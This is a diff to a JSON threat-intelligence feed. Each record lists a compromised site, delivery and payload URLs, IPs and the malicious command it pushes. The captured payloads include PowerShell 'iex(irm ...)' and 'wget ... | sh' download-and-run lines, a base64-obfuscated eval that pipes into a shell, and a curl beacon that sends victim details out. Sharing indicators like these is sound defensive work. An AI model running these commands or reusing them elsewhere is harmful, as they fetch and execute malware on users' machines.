@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "24atllocksmithllc.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "106.0.62.77"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://ballardinteractive[.]com/OT >nul\";iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxjkybzg06l90omlgufg6y5h",
+    "ScannedAt": "2026-12-11T22:51:18.530000+00:00"
+  },
+  {
     "UrlDomain": "ninjacart.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -1163,79 +1189,5 @@
     ],
     "ReportId": "cmxgsbctk00qr0omlyn744j0t",
     "ScannedAt": "2026-12-09T23:54:04.899000+00:00"
-  },
-  {
-    "UrlDomain": "tindogrecords.com",
-    "DeliveryUrl": [
-      "hostmail2276.net"
-    ],
-    "PayloadUrl": [
-      "https://hostmail2276.net/b/3TmSESOB?d",
-      "https://hostmail2276.net/b/MF0W1ivV?d"
-    ],
-    "IP": [
-      "141.193.213.10"
-    ],
-    "Related": [
-      {
-        "Value": "https://hostmail2276.net/b/3TmSESOB?d>wgs&f^indstr",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c cd\\Users\\Public&\"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\" --hea^dless --dump-do^m https://hostmail2276[.]net/b/3TmSESOB?d>wgs&f^indstr /c:\"$xiu6wwy5=1\" wgs>zjb.ps1&type zjb.ps1|power^shell -",
-    "ResolvedDownloadUrl": [
-      "https://hostmail2276.net/b/3TmSESOB?d>wgs&f^indstr"
-    ],
-    "ReportId": "cmxgqc8uk00oj0omlph7brkbu",
-    "ScannedAt": "2026-12-09T22:58:47.168000+00:00"
-  },
-  {
-    "UrlDomain": "carlosmotoa.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "http://timelevel12.com/big"
-    ],
-    "IP": [
-      "160.153.0.91"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "_96c8=e2f623220f;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC81NGZjMTA3NjU0M2Y4YzQ0MWU0NzQzYzQ3MTJjMjViN2E3OWY5ZDAxMTc0NDBkYTI0MmQxMTIxODIxNzNhMTBlJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxgpm0mh00110omlvuez998o",
-    "ScannedAt": "2026-12-09T22:38:23.467000+00:00"
-  },
-  {
-    "UrlDomain": "www.justgorgeous.com.au",
-    "DeliveryUrl": [
-      "cloflare-codes.beer",
-      "script.google.com",
-      "script-six-tawny.vercel.app",
-      "2fwww.justgorgeous.com"
-    ],
-    "PayloadUrl": [
-      "https://script-six-tawny.vercel.app/lin",
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/win",
-      "https://script-six-tawny.vercel.app/mac"
-    ],
-    "IP": [
-      "67.20.76.247"
-    ],
-    "Related": [],
-    "Payload": "curl -sL -d \"id=27f97c22-8101-4640-9dab-9f02cce5f98c&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fwww[.]justgorgeous[.]com[.]au%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T22%3A32%3A59.867Z&lastShellAt=2026-12-09T22%3A32%3A59.867Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
-    "ResolvedDownloadUrl": [
-      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
-      "https://script-six-tawny.vercel.app/lin"
-    ],
-    "ReportId": "cmxgpfca50a8e0oml9qybjrw3",
-    "ScannedAt": "2026-12-09T22:33:11.991000+00:00"
   }
 ]
